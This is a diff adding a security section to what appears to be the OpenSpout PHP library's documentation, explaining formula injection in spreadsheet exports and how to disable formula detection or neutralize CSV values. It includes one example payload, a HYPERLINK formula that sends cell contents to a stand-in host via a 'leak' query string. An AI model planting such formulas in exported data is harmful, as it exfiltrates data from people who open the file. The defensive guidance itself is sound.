@@ -764,6 +764,38 @@ $cell = Cell::fromValue('Order 4711', null, null, Hyperlink::toCell('A42', 'Orde
 $cell = Cell::fromValue('Click me', null, null, Hyperlink::toUrl('https://example.com')->withTooltip('Opens example.com'));
 ```
 
+## Formulas and untrusted data
+
+`Cell::fromValue()`, and therefore `Row::fromValues()`, `Row::fromValuesWithStyle()` and `Row::fromValuesWithStyles()`,
+turn every string starting with `=` into a `FormulaCell`. This is convenient when you write your own formulas, but it
+is dangerous with data you don't control (user input, database content, imported files): a value such as
+`=HYPERLINK("https://example.com/?leak="&A1, "Click me")` would be written as a real formula, and evaluated by the
+spreadsheet application that opens the file. This is known as formula injection
+([CWE-1236](https://cwe.mitre.org/data/definitions/1236.html)).
+
+Pass `detectFormulas: false` to keep such strings as plain text: they become a `StringCell` instead of a `FormulaCell`.
+Other value types (numbers, booleans, dates...) are not affected.
+
+```php
+use OpenSpout\Common\Entity\Cell;
+use OpenSpout\Common\Entity\Row;
+
+Cell::fromValue('=SUM(A1:A2)');                         // FormulaCell
+Cell::fromValue('=SUM(A1:A2)', detectFormulas: false);  // StringCell, shown as "=SUM(A1:A2)"
+
+$row = Row::fromValues($untrustedValues, detectFormulas: false);
+$row = Row::fromValuesWithStyle($untrustedValues, $style, detectFormulas: false);
+$row = Row::fromValuesWithStyles($untrustedValues, $columnStyles, detectFormulas: false);
+```
+
+> #### Note on CSV files
+>
+> This protects XLSX and ODS files only, where a `StringCell` is always stored as text.
+> A CSV file has no cell types: the CSV writer writes a `StringCell` and a `FormulaCell` the same way, and
+> spreadsheet applications may evaluate any value starting with `=`, `+`, `-`, `@`, a tab or a carriage return when
+> opening it. If you write untrusted data to CSV, you need to neutralize those values yourself, for example by
+> prefixing them with a single quote (`'`), as recommended by [OWASP](https://owasp.org/www-community/attacks/CSV_Injection).
+
 ## Playing with sheets
 
 When creating a XLSX or ODS file, it is possible to control which sheet the data will be written into. At any time, you
